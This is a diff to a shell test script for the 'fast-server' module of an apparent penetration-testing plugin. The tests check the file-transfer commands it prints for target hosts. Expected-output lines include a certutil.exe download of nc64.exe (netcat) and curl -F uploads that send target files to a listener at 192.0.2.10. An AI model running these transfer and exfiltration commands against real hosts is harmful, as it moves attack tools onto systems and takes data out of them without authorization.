@@ -56,6 +56,14 @@ print -rl -- '#!/usr/bin/env sh' 'cat "${II_FS_LOCATE_RESULTS:-/dev/null}"' \
   >"${tmp_dir}/bin/locate"
 chmod +x "${tmp_dir}/bin/locate"
 
+# Fake uploadserver: logs its arguments (port, --bind, --directory) and exits.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$*" >>"${II_FS_US_LOG:-/dev/null}"' \
+  'exit 0' \
+  >"${tmp_dir}/bin/uploadserver"
+chmod +x "${tmp_dir}/bin/uploadserver"
+
 export PATH="${tmp_dir}/bin:${PATH}"
 export II_CONFIG_FILE=/dev/null
 export II_COLOR=never
@@ -63,6 +71,7 @@ export NO_COLOR=1
 export II_MODULE_DIR="${root}/src/module"
 export II_FS_STATE_DIR="${tmp_dir}/state"
 export II_FS_SERVER_LOG="${tmp_dir}/server.log"
+export II_FS_US_LOG="${tmp_dir}/us.log"
 export II_FZF_ARGS_LOG="${tmp_dir}/fzf.args"
 export lhost=192.0.2.10
 source "${root}/src/zsh/ii.plugin.zsh"
@@ -160,17 +169,78 @@ unset II_FS_PROMPTS
 grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:80/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t11.out"
 grep -F -- $'mytool\t'"${tmp_dir}"/www/nc64.exe "${tmp_dir}/state/bins.tsv"
 
-# 12. Download is reserved but not implemented yet.
-set +e
-ii m fast-server download >"${tmp_dir}/t12.out" 2>"${tmp_dir}/t12.err"
-t12_status=$?
-set -e
-[[ "$t12_status" == 2 ]]
-grep -Fx 'ii: fast-server: download is not implemented yet' "${tmp_dir}/t12.err"
+# 12. Basic cmd download: curl.exe -F command, uploadserver args logged (port + cwd).
+cwd="$(pwd)"
+II_FS_FREE_PORTS='80' ii m fast-server download --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d1.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/d1.out"
+grep -Fx "curl.exe -F \"files=@%TEMP%\\nc64.exe\" \"http://192.0.2.10:80/upload\"" "${tmp_dir}/d1.out"
+grep -Fx "receiving nc64.exe into ${cwd} on 0.0.0.0:80; collisions auto-rename to \"<name> (N).ext\"; Ctrl-C to stop" "${tmp_dir}/d1.out"
+grep -F '80 --bind 0.0.0.0 --directory' "${tmp_dir}/us.log"
 
-# 13. No subcommand prints module usage; unknown options fail with status 2.
+# 13. Download port scan falls through occupied ports to the first free one.
+II_FS_FREE_PORTS='84' ii m fast-server download --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d2.out"
+grep -Fx "curl.exe -F \"files=@%TEMP%\\nc64.exe\" \"http://192.0.2.10:84/upload\"" "${tmp_dir}/d2.out"
+
+# 14. Download explicit lport in use fails without fallback.
+set +e
+II_FS_FREE_PORTS='' ii m fast-server download --shell cmd \
+  --rfile '%TEMP%\nc64.exe' --lport 80 >"${tmp_dir}/d3.out" 2>"${tmp_dir}/d3.err"
+d3_status=$?
+set -e
+[[ "$d3_status" == 1 ]]
+grep -Fx 'ii: fast-server: port 80 is already in use' "${tmp_dir}/d3.err"
+
+# 15. Download bare rfile joins the bash default dir (/tmp).
+II_FS_FREE_PORTS='80' ii m fast-server download --shell bash \
+  --rfile nc64.exe >"${tmp_dir}/d4.out"
+grep -Fx "curl -F \"files=@/tmp/nc64.exe\" \"http://192.0.2.10:80/upload\"" "${tmp_dir}/d4.out"
+
+# 16. Download bare rfile joins the powershell default dir ($env:temp).
+II_FS_FREE_PORTS='80' ii m fast-server download --shell powershell \
+  --rfile nc64.exe >"${tmp_dir}/d5.out"
+grep -Fx "curl.exe -F \"files=@\$env:temp\\nc64.exe\" \"http://192.0.2.10:80/upload\"" "${tmp_dir}/d5.out"
+
+# 17. Download missing rfile fails with a hint (status 1).
+set +e
+II_FS_FREE_PORTS='80' ii m fast-server download --shell cmd >"${tmp_dir}/d6.out" 2>"${tmp_dir}/d6.err"
+d6_status=$?
+set -e
+[[ "$d6_status" == 1 ]]
+grep -Fx 'ii: fast-server: rfile is required (target file path); use --rfile PATH' "${tmp_dir}/d6.err"
+
+# 18. Download missing lhost fails before any port work.
+unset lhost
+set +e
+II_FS_FREE_PORTS='80' ii m fast-server download --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d7.out" 2>"${tmp_dir}/d7.err"
+d7_status=$?
+set -e
+[[ "$d7_status" == 1 ]]
+grep -Fx 'ii: fast-server: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/d7.err"
+export lhost=192.0.2.10
+
+# 19. Download fails cleanly when uploadserver is absent (python3 still present).
+mkdir -p "${tmp_dir}/bin-nous" "${tmp_dir}/fakehome"
+cp "${tmp_dir}/bin/python3" "${tmp_dir}/bin-nous/python3"
+sys_path="${PATH#"${tmp_dir}/bin":}"
+set +e
+(
+  export PATH="${tmp_dir}/bin-nous:${sys_path}"
+  export HOME="${tmp_dir}/fakehome"
+  II_FS_FREE_PORTS='80' ii m fast-server download --shell cmd \
+    --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d8.out" 2>"${tmp_dir}/d8.err"
+)
+d8_status=$?
+set -e
+[[ "$d8_status" == 1 ]]
+grep -Fx 'ii: fast-server: required command not found: uploadserver' "${tmp_dir}/d8.err"
+
+# 20. No subcommand prints module usage (both directions); unknown options fail with status 2.
 ii m fast-server >"${tmp_dir}/t13.out"
 grep -Fx 'usage: ii m fast-server upload --shell (cmd|powershell|bash) [--lfile PATH] [--rdir DIR] [--lport N]' "${tmp_dir}/t13.out"
+grep -Fx '       ii m fast-server download --shell (cmd|powershell|bash) [--rfile PATH] [--lport N]' "${tmp_dir}/t13.out"
 set +e
 ii m fast-server upload --shell cmd --bogus >"${tmp_dir}/t14.out" 2>"${tmp_dir}/t14.err"
 t14_status=$?
@@ -178,4 +248,4 @@ set -e
 [[ "$t14_status" == 2 ]]
 grep -Fx 'ii: fast-server: unknown upload option: --bogus' "${tmp_dir}/t14.err"
 
-print 'fast-server upload contract passed'
+print 'fast-server contract passed'
